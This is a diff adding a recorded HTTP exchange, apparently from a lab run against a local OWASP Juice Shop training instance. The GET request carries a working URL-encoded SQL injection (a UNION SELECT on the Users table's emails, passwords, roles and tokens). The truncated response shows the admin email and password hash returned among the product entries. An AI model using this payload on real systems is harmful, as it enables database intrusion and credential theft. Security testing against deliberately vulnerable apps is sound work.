@@ -1,0 +1,23 @@
+{
+ "request": {
+  "method": "GET",
+  "url": "http://localhost:8089/rest/products/search?q=%27%29%29%20UNION%20SELECT%20id%2Cemail%2Cpassword%2Crole%2CdeluxeToken%2C6%2C7%2C8%2C9%2C10%20FROM%20Users--"
+ },
+ "response": {
+  "status": 200,
+  "headers": {
+   "Access-Control-Allow-Origin": "*",
+   "X-Content-Type-Options": "nosniff",
+   "X-Frame-Options": "SAMEORIGIN",
+   "Permissions-Policy": "payment=(self)",
+   "X-Recruiting": "/#/jobs",
+   "Content-Type": "application/json; charset=utf-8",
+   "Content-Length": "39593",
+   "ETag": "W/\"9aa9-SbmE2Mwuqju7nOyxgieS3bQagmg\"",
+   "Vary": "Accept-Encoding",
+   "Date": "Wed, 16 Dec 2026 18:28:31 GMT",
+   "Connection": "close"
+  },
+  "body": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juice-1x.avif\",\"format\":\"image/avif\",\"density\":\"1x\"},{\"file\":\"apple_juice-2x.avif\",\"format\":\"image/avif\",\"density\":\"2x\"},{\"file\":\"apple_juice-3x.avif\",\"format\":\"image/avif\",\"density\":\"3x\"}],\"createdAt\":\"2026-12-16 15:14:57.448 +00:00\",\"updatedAt\":\"2026-12-16 18:27:41.603 +00:00\",\"deletedAt\":null},{\"id\":1,\"name\":\"admin@juice-sh.op\",\"description\":\"0192023a7bbd73250516f069df18b500\",\"price\":\"admin\",\"deluxePrice\":\"\",\"image\":6,\"alternateImages\":7,\"createdAt\":8,\"updatedAt\":9,\"deletedAt\":10},{\"id\":2,\"name\":\"Orange Juice (1000ml)\",\"description\":\"Made from oranges hand-picked by Uncle Dittmeyer.\",\"price\":2.99,\"deluxePrice\":2.49,\"image\":\"orange_juice.jpg\",\"alternateImages\":[{\"file\":\"orange_juice-1x.avif\",\"format\":\"image/avif\",\"density\":\"1x\"},{\"file\":\"orange_juice-2x.avif\",\"format\":\"image/avif\",\"density\":\"2x\"},{\"file\":\"orange_juice-3x.avif\",\"format\":\"image/avif\",\"density\":\"3x\"}],\"createdAt\":\"2026-12-16 15:14:57.448 +00:00\",\"updatedAt\":\"2026-12-16 15:14:57.448 +00:00\",\"deletedAt\":null},{\"id\":2,\"name\":\""
+ }
+}
